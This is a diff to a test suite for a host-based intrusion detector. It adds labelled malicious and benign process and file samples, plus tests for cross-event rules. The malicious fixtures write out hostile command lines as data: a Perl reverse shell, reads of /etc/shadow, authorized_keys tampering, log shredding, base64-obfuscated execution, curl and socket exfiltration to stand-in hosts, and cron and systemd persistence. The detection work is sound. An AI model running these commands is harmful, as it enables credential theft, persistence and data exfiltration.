@@ -99,6 +99,49 @@ BAD = [
     ("tmp_exec_file", fil(category="tmp_exec", path="/tmp/dropper", executable=True)),
     ("system_bin", fil(category="system_bin", path="/usr/bin/ls", change="modified")),
     ("new_suid", fil(category="system_bin", path="/usr/bin/x", change="mode", mode="4755")),
+    ("new_suid", proc(name="chmod", cmdline="chmod 4755 /var/tmp/.x")),
+    ("new_suid", proc(name="cp", cmdline="cp /bin/true /var/tmp/.x")),
+    (
+        "reverse_shell",
+        proc(
+            name="perl",
+            cmdline='perl -e use Socket;socket(S,PF_INET);connect(S,x);open(STDIN,">&S")',
+        ),
+    ),
+    (
+        "reverse_shell",
+        proc(
+            name="sh",
+            cmdline="/bin/sh -i",
+            connections=[{"raddr": "127.0.0.1", "rport": 9, "status": "ESTABLISHED"}],
+        ),
+    ),
+    ("credentials", proc(name="cat", cmdline="cat /etc/shadow")),
+    ("credentials", proc(name="tee", cmdline="tee -a /home/u/.ssh/authorized_keys")),
+    ("log_tamper", proc(name="shred", cmdline="shred -u /var/log/auth.log")),
+    ("log_tamper", proc(name="sed", cmdline="sed -i /Failed/d /var/log/auth.log")),
+    (
+        "obfuscated_exec",
+        proc(
+            name="python3",
+            cmdline="python3 -c import base64,os;os.system(base64.b64decode('aWQ=').decode())",
+        ),
+    ),
+    ("exfil", proc(name="curl", cmdline="curl --data-binary @/tmp/a.tgz http://x/up")),
+    (
+        "exfil",
+        proc(
+            name="python3",
+            cmdline="python3 -c import socket;s=socket.create_connection(('h',1));"
+            "s.sendall(open('/tmp/a','rb').read())",
+        ),
+    ),
+    ("scanner", proc(name="nc", cmdline="nc -z 10.0.0.1 1-600")),
+    ("persistence", proc(name="crontab", cmdline="crontab -u bob -")),
+    (
+        "persistence",
+        proc(name="systemctl", cmdline="systemctl enable evil.timer", parent_chain=["bash"]),
+    ),
 ]
 BENIGN = [
     proc(name="dbus-daemon", exe="/usr/bin/dbus-daemon", exe_deleted=True),  # package upgrade
@@ -111,6 +154,15 @@ BENIGN = [
          connections=[{"raddr": "8.8.4.4", "rport": 443, "status": "ESTABLISHED"}]),
     fil(category="system_bin", path="/usr/bin/ls", change="modified", by_name="apt"),
     fil(category="tmp_exec", path="/tmp/x", change="deleted"),
+    proc(name="passwd", cmdline="passwd bob", open_files=["/etc/shadow"]),
+    proc(name="ls", cmdline="ls -l /etc/shadow"),
+    proc(name="crontab", cmdline="crontab -l"),
+    proc(name="systemctl", cmdline="systemctl enable nginx", parent_chain=["dpkg", "apt"]),
+    proc(name="nc", cmdline="nc -z localhost 5432"),
+    proc(name="rm", cmdline="rm /var/log/syslog.1.gz"),
+    proc(name="cp", cmdline="cp /etc/hosts /tmp/hosts.bak"),
+    proc(name="curl", cmdline="curl -o /tmp/report.pdf https://example.com/r.pdf"),
+    proc(name="base64", cmdline="base64 -d"),
 ]  # fmt: skip
 
 
@@ -312,3 +364,63 @@ def test_retention_prunes_host_events(db, settings, tenant):
     db.commit()
     assert run_cleanup(db, settings, now=now)["host_events"] == 1
     assert len(db.scalars(select(HostEvent)).all()) == 1
+
+
+# ------------------------------------------------------------------ cross-event rules
+def run_ctx(events):
+    det, out = HostDetector(None), []
+    for i, e in enumerate(events):
+        e = {**e, "ts_ms": 1_000_000 + e.pop("at", i * 100), "pid": 100 + i, "ppid": 7}
+        out.append(det._context("a1", e))  # noqa: SLF001
+    return [v.kind if v else None for v in out]
+
+
+def test_ctx_download_piped_to_shell():
+    assert run_ctx(
+        [proc(name="curl", cmdline="curl -s http://h/x.sh"), proc(name="sh", cmdline="sh")]
+    ) == [None, "host_download_exec"]
+    assert run_ctx(
+        [
+            proc(name="curl", cmdline="curl -s http://h/x.sh"),
+            proc(name="sh", cmdline="sh run.sh", at=900),
+        ]
+    ) == [None, None]
+    assert run_ctx(
+        [
+            proc(name="curl", cmdline="curl -s http://h/x.sh"),
+            proc(name="sh", cmdline="sh", at=20_000),
+        ]
+    ) == [None, None]
+
+
+def test_ctx_download_then_run():
+    got = run_ctx([
+        proc(name="curl", cmdline="curl -so /var/tmp/.k http://h/x"),
+        proc(name="chmod", cmdline="chmod +x /var/tmp/.k"),
+    ])  # fmt: skip
+    assert got == ["host_download_exec", "host_download_exec"]
+
+
+def test_ctx_decode_piped_to_shell():
+    assert run_ctx([proc(name="base64", cmdline="base64 -d"), proc(name="sh", cmdline="sh")]) == [
+        None,
+        "host_obfuscated_exec",
+    ]
+
+
+def test_ctx_archive_then_send():
+    assert run_ctx(
+        [
+            proc(name="tar", cmdline="tar czf /tmp/a.tgz /etc"),
+            proc(name="nc", cmdline="nc -w 3 h 1"),
+        ]
+    ) == [None, "host_exfil"]
+    assert run_ctx([proc(name="nc", cmdline="nc -w 3 h 1")]) == [None]
+
+
+def test_ctx_ssh_burst_and_discovery():
+    ssh = [proc(name="ssh", cmdline=f"ssh -o BatchMode=yes u{i}@h") for i in range(6)]
+    assert run_ctx(ssh)[-1] == "host_bruteforce" and run_ctx(ssh)[:5] == [None] * 5
+    rec = [proc(name=n, cmdline=n) for n in ("id", "ip", "ps", "ss", "uname")]
+    assert run_ctx(rec) == [None] * 4 + ["host_discovery"]
+    assert run_ctx(rec[:4]) == [None] * 4
